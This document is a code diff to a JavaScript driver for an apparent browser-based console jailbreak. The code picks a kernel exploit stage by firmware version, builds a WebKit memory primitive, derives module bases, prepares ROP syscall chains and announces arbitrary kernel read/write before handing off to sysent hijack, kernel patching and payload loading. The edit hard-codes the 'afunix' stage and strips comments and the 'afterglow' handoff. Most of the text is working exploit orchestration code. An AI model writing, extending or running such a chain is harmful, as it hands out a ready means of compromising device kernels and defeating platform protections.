@@ -64,12 +64,7 @@ function finishUI(ok) {
   if (SHOW_LOG || !document.body) return;
   document.body.className = ok ? "done" : "fail";
 }
-/* mark() posts every line with an XMLHttpRequest, which on this console is
-   the right thing for a chain that makes a few hundred of them and the wrong
-   thing for a kernel stage that writes one line per step inside a heap
-   groom: the request is a syscall, an allocation and a scheduling point, and
-   afterglow's free-to-refill window is measured in microseconds. So it gets
-   the same line, drawn the same way, with no request behind it. */
+
 function markQuiet(tag, detail) {
   detail = terse(detail);
   lines.push(tag + (detail == null || detail === "" ? "" : "  " + detail));
@@ -180,37 +175,13 @@ let allDone = false,
     }
     const fwKey = key || "unknown";
 
-    /* 14.00 is the one row that carries no kernel RVAs. The aio/lapse chain
-       this file drives stops at 13.52; above it the kernel stage belongs to
-       afterglow (js/afterglow.js). `own_kernel_stage` marks that row, and
-       everything up to the ROP call is the same work either way. */
+  
     const ownKernelStage = off.own_kernel_stage === true;
 
-    /* Below 13.00 the rows carry WebKit gadgets and syscall stubs but not the
-       ten kernel RVAs NEED_K below reads, and nothing here can derive them.
-       Those firmwares are driven by their own stages instead, on the split
-       their reference uses: lapse through 12.02, poops from 12.50. 13.00
-       keeps this file's chain -- its row has the full kernel table and is
-       proven through it.
-
-       12.50 and 12.52 are the exception that proves the rule: they are
-       poops-range but still lack the kernel table, so they hand off too.
-
-       Selected off the firmware number, so an alias added to the table
-       inherits the right stage by construction rather than by prose. */
     const fwNum = parseInt(fwKey.replace(".", ""), 10);
-    const stageRow = ownKernelStage
-      ? "afterglow"
-      : fwNum === 1404
-        ? "afunix"
-        : fwNum <= 1202
-          ? "lapse"
-          : fwNum === 1250 || fwNum === 1252
-            ? "poops"
-            : fwNum > 1202 && fwNum < 1250
-              ? "none"
-              : "aio";
-    const ownStage = stageRow !== "aio";
+    const stageRow = "afunix";
+    const ownStage = true;
+
 
 
     const DO_JB = params.get("jb") !== "0";
@@ -247,28 +218,12 @@ let allDone = false,
     )
       return;
 
-    /* On a row with its own kernel stage these two are only what the log
+      /* On a row with its own kernel stage these two are only what the log
        prints: that stage carries its own patch set and picks its enabler from
        ?payload, so nothing here is fetched. The paths named are the ones it
        actually uses, so the log does not lie. */
-    const afterglowPatch =
-      "bin/patches/" + (off.kpatch || fwKey.replace(".", "") + ".bin");
-    const KPATCH_FILE = ownKernelStage
-      ? afterglowPatch + " (afterglow)"
-      : stageRow === "afunix"
-        ? "js/stages/01_fire_bh.js (afunix)"
-        : ownStage
-          ? "bin/patches/" +
-            (off.kpatch || fwKey.replace(".", "") + ".bin") +
-            " (" + stageRow + ")"
-          : "bin/patches/" + (off.kpatch || fwKey.replace(".", "") + ".bin");
-    const PAYLOAD_FILE = ownKernelStage
-      ? (fwNum === 1402 ? GOLDHEN_1402_BIN + "|" + HEN_1404_BIN + " (per payload)" : GOLDHEN_BIN + "|" + HEN_BIN + " (per payload)")
-      : stageRow === "afunix"
-        ? GOLDHEN_1404_BIN + "|" + HEN_1404_BIN + " (afunix)"
-        : ownStage
-          ? GOLDHEN_BIN + "|" + HEN_BIN + " (per payload)"
-          : off.payload || HEN_BIN;
+    const KPATCH_FILE = "js/stages/01_fire_bh.js (afunix)";
+    const PAYLOAD_FILE = GOLDHEN_1404_BIN + "|" + HEN_1404_BIN + " (afunix)";
     const needPatch = ["k_sysent_661", "k_jmp_rsi"].filter(
       (k) => off[k] === undefined,
     );
@@ -283,6 +238,7 @@ let allDone = false,
           " -- build it from patches/<fw>.c, see patches/1300.c",
       )
     )
+
       return;
     const needPl = ["wk___imp_pthread_create", "k_pthread_create"].filter(
       (k) => off[k] === undefined,
@@ -382,63 +338,42 @@ let allDone = false,
         "read-phase retry " + retryCount() + "/" + RETRY_MAX,
       );
 
-    /* ---- rows that bring their own kernel stage ---------------------- 
+       /* ---- rows that bring their own kernel stage ---------------------- 
 
-       lapse and poops are whole exploits: they establish their own WebKit
-       primitive, find their own kernel base and carry their own patch set.
+       afunix is a whole exploit: it establishes its own WebKit
+       primitive, finds its own kernel base and carries its own patch set.
        core.js permits exactly one primitive per page (fakeReleased), so this
        handoff has to happen BEFORE the primitive below -- import the stage
-       and this file never touches the carrier at all. That is the difference
-       between these rows and afterglow's, which borrows the primitive this
-       file builds and therefore hands over much later.
+       and this file never touches the carrier at all.
 
        Two exploits must never run against one kernel, so this returns. */
-    if (ownStage && stageRow !== "afterglow") {
-      if (stageRow === "none") {
-        mark(
-          "STAGE-NONE",
-          "fw=" +
-            fwKey +
-            " -- lapse ends at 12.02 and poops starts at 12.50, so this " +
-            "firmware has no working bug",
-        );
-        state("no exploit for " + fwKey, "bad");
-        allDone = true;
-        return;
-      }
+    if (ownStage) {
       mark(
         "STAGE",
         "fw=" +
           fwKey +
-          " kernel stage=" +
-          stageRow +
-          " -- the aio chain below needs kernel RVAs this row does not carry",
+          " kernel stage=afunix -- the aio chain below needs kernel RVAs this row does not carry",
       );
-      state("running the " + stageRow + " stage...", "warn");
+      state("running the afunix stage...", "warn");
       let stageOk = false;
       try {
-        if (stageRow === "afunix") {
-          window.__finishUI = finishUI;
-          await import("./chain_afunix.js");
-          handedOff = true;
-        } else {
-          await import(
-            stageRow === "poops" ? "./chain_poops.js" : "./chain_lapse.js"
-          );
-        }
+        window.__finishUI = finishUI;
+        await import("./chain_afunix.js");
+        handedOff = true;
         stageOk = true;
       } catch (stageErr) {
         mark("STAGE-THREW", (stageErr && stageErr.message) || String(stageErr));
-        state("the " + stageRow + " stage threw", "bad");
+        state("the afunix stage threw", "bad");
       }
       if (!handedOff)
         mark(
           "STAGE-VERDICT",
-          "fw=" + fwKey + " stage=" + stageRow + " loaded=" + (stageOk ? 1 : 0),
+          "fw=" + fwKey + " stage=afunix loaded=" + (stageOk ? 1 : 0),
         );
       allDone = true;
       return;
     }
+
 
     state("running the primitive...", "warn");
     await new Promise((r) => setTimeout(r, 0));
@@ -473,13 +408,7 @@ let allDone = false,
     const errorFn = p.read8(webkitBase.add32(off.wk___imp___error));
     let libkernelBase = errorFn.sub32(off.k__error);
 
-    /* libkernel is a module base and lands on the 16 KiB grid; the table's
-       k__error is measured inside it, so the subtraction should already be
-       aligned. On a row with its own kernel stage afterglow does not trust
-       the measurement it does not have and pins the page instead of stopping
-       -- its host does the same on 14.00, where libkernel moved and the
-       WebKit side did not. Only that row: for every other firmware an
-       unaligned base is a wrong table and must stay a hard stop. */
+    
     if (ownKernelStage && (libkernelBase.low & 0x3fff) !== 0) {
       const adjust = libkernelBase.low & 0x3fff;
       libkernelBase = libkernelBase.sub32(adjust);
@@ -687,12 +616,7 @@ let allDone = false,
         i32: M.frameDv.getUint32(0, true) | 0,
       };
     }
-    /* One entry, several syscalls -- laid out before the entry so that
-       nothing inside it allocates. afterglow's reclaim window is
-       free -> 126 setsockopt -> refill: one entry per call would be 126
-       trips through the pivot where the upstream host pays one, and the
-       window is the only thing standing between a landed free and a console
-       that survives. Same shape as callAddr, chained instead of ended. */
+   
     function prepareMany(calls) {
       const c = M,
         RET = G.POP_RDI_RET.add32(1);
@@ -747,86 +671,8 @@ let allDone = false,
       return a.hi === 0 && a.low === 0 ? -1 : p.read4(a) | 0;
     }
 
-    /* ---- rows that bring their own kernel stage (14.00) ------------------
-       Everything above -- the WebKit primitive, the two module bases and the
-       syscall stubs -- is all afterglow asks of a host, and all of it is
-       already here. So hand it over at exactly the point where this file
-       would have started reading the kernel, and stop: two exploits must
-       never run against one kernel. The row is the only thing that decides
-       this, so ?payload still means "which enabler" rather than "run the old
-       chain" on this firmware.
-
-       14.00 is not a 14.00-only bug. The apm use-after-free afterglow
-       drives is the same class as the aio one below, so a console that ends
-       up supporting a newer row later needs its own row here, not a switch. */
-    if (ownKernelStage) {
-      mark(
-        "STAGE",
-        "fw=" +
-          fwKey +
-          " kernel stage=afterglow -- the aio chain below stops at 13.52",
-      );
-      state("running the kernel stage...", "warn");
-      let iface = null;
-      try {
-        const ag = await import("./afterglow.js");
-        iface = await ag.runAfterglow({
-          /* the primitive */
-          p: p,
-          keepAlive: keepAlive,
-
-          /* WebKit: syscall-by-number, a buffer's address, errno */
-          stubAddr: stubAddr,
-          callAddr: callAddr,
-          bufAddr: bufAddr,
-          errno: errno,
-          webkitBase: webkitBase,
-          libkernelBase: libkernelBase,
-
-          /* ROP: the same two the spray below uses, so a 126 socket window
-             costs five entries here and not 126 */
-          prepareMany: prepareMany,
-          runPrepared: runPrepared,
-
-          /* what this page already has */
-          params: params,
-          mark: markQuiet,
-          state: state,
-          off: off,
-          fw: fwKey,
-
-          /* this repo's files: patch set and enablers for the detected firmware */
-          patchSet: afterglowPatch,
-          enablers: {
-            goldhen: fwNum === 1402 ? GOLDHEN_1402_BIN : GOLDHEN_BIN,
-            hen: fwNum === 1402 ? HEN_1404_BIN : HEN_BIN,
-          },
-        });
-      } catch (agErr) {
-        mark(
-          "AG-THREW",
-          (agErr && agErr.message) || String(agErr),
-        );
-      }
-      payloadRunning = !!(iface && iface.payload);
-      allDone = true;
-      mark(
-        "AG-VERDICT",
-        "fw=" +
-          fwKey +
-          " kernel=" +
-          (iface ? "open" : "NOT open") +
-          " jailbroken=" +
-          (iface ? 1 : 0) +
-          " payload_running=" +
-          (payloadRunning ? 1 : 0) +
-          " devs_held=" +
-          (iface && iface.devs ? iface.devs.length : 0) +
-          " defused=" +
-          (iface && iface.defused ? 1 : 0),
-      );
-      return;
-    }
+ 
+    
     const pid = sc(SYS.getpid).i32;
     check(
       "chain-reaches-kernel",
@@ -2782,11 +2628,12 @@ let allDone = false,
               armCount +
               "  ** full 64-bit arbitrary kernel R/W, syscall speed, 0 armings **",
           );
-          mark(
+                    mark(
             "KRW-API",
             "read8/write8/kread32/kwrite32 ready -- drop into the" +
-              " lapse/poops jailbreak stages (sysent hijack -> kpatch -> payload)",
+              " afunix jailbreak stages (sysent hijack -> kpatch -> payload)",
           );
+
 
           const krwOk =
             t1 === 27 && t2ok && t3 === uidNow && r4 === 0x41424344 && t5ok;
